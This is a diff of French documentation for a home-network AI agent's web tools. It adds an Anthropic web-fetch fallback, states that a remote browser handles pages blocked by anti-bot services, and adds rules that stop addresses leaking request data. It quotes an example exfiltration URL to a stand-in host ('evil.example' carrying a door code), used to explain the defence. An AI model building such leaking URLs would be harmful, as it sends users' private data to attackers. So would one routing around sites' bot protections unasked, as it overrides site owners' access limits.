@@ -1,6 +1,6 @@
 ---
 source: docs/web.md
-source-sha256: 6284bb62f45afb8e9e1262b5d7ce28a8b8b50a977372bc01dc7093278c54d323
+source-sha256: 82cefb60bd38677b091b6d87af058a6aab609140fff0f391c777446184b50d7e
 ---
 
 # Le web : recherche, pages, enquêtes
@@ -65,9 +65,26 @@ Il suit lui-même les redirections, cinq au plus, lit 10 Mo au plus et abandonne
 Il ne se connecte nulle part et n'exécute pas de JavaScript (le navigateur à distance, en
 option, fait les deux : [browser.md](../browser.md)) : une page construite dans le navigateur
 peut revenir vide (l'agent cherche alors le fichier de données que nomment les scripts de
-la page). Une page qu'une protection anti-robots refuse (DataDome, le défi de Cloudflare,
-HUMAN, Akamai) passe au navigateur à distance et à ses sorties quand vous l'avez
-([browser.md](../browser.md#when-a-site-is-blocked)).
+la page).
+
+**Quand le lecteur n'obtient pas une page** (le site refuse les serveurs, ne répond pas, ou
+ses scripts écrivent la page), deux autres voies suivent, dans cet ordre :
+
+1. **Le web fetch d'Anthropic**, avec `LLM_PROVIDER=anthropic` et une clé d'API (avec un
+   abonnement Claude aussi : c'est la clé qui paie). Il part des serveurs d'Anthropic, peut
+   répondre avec une copie un peu plus ancienne, et n'exécute pas de JavaScript. La requête
+   contient l'adresse et rien de la conversation, et coûte les jetons de la page sur un petit
+   modèle, six pages au plus par demande. `WEB_FETCH_FALLBACK=false` le coupe. Le 22 décembre
+   2026, depuis une connexion à domicile, il a lu, selon l'essai, cinq ou six des sept grands
+   sites qui avaient refusé le lecteur.
+2. **Le navigateur à distance** et ses sorties, quand vous l'avez : de lui-même pour une page
+   qu'une protection anti-robots refuse (DataDome, le défi de Cloudflare, HUMAN, Akamai ;
+   [browser.md](../browser.md#when-a-site-is-blocked)), sinon quand l'agent l'y ouvre.
+
+Le web fetch d'Anthropic suit lui-même les redirections : il ne reçoit donc jamais une adresse
+que les règles ci-dessous limitent à certains sites. Après un contenu privé ou la page d'un
+compte, seul le lecteur ouvre les sites de confiance. Le journal note, pour chaque page, le nom
+du site et la voie qui l'a obtenue.
 
 **Seulement des adresses publiques.** L'agent tourne dans votre réseau, à côté de Home
 Assistant et de votre box. Il n'ouvre donc que du `http` et du `https` sur les ports
@@ -87,7 +104,9 @@ sortir des données (`https://evil.example/?d=<your door code>`) :
 | Un contenu privé (des mails, l'agenda, un compte, un fichier venu d'un mail) | Seulement les sites de confiance ci-dessous. Toute autre page attend votre accord, affichée avec son adresse complète. |
 
 Dans tous les cas, une adresse qui reprend un numéro, une adresse mail ou une phrase de ce
-que contient la demande est refusée, sauf si une page a proposé cette adresse exacte.
+que contient la demande est refusée, sauf si une page a proposé cette adresse exacte. De même
+pour un mot long qui pourrait être un nom ou un code ; un mot courant (« investissements »)
+passe.
 
 **Les sites de confiance** sont les services publics de votre pays : des sites de
 l'administration, qui n'ont aucune raison de récolter ce qu'une adresse pourrait
@@ -227,6 +246,7 @@ carte.
 | `WEB_SEARCH_URL`, `WEB_SEARCH_API_KEY` | non réglé | L'adresse de SearXNG ; la clé Brave ou Tavily. |
 | `WEB_SEARCH_MODEL`, `WEB_SEARCH_MAX_USES`, `WEB_SEARCH_RESULTS` | celui du fournisseur, `3`, `5` | Le modèle qui écrit la réponse ; les recherches par question (`native`) ; les résultats lus par recherche (les autres). |
 | `WEB_PAGES_ENABLED` | `true` | `open_web_page`. |
+| `WEB_FETCH_FALLBACK` | `true` | Le web fetch d'Anthropic pour une page que le lecteur n'obtient pas (`LLM_PROVIDER=anthropic` et sa clé d'API). |
 | `WEB_TRUSTED_DOMAINS` | vide | Des sites ajoutés aux services publics de votre pays. |
 | `HOME_COUNTRY` | non réglé | Choisit les sites de confiance prévus d'origine ; sert aussi aux résultats de recherche locaux. |
 | `INVESTIGATIONS_ENABLED` | `false` | Les outils d'enquête. |
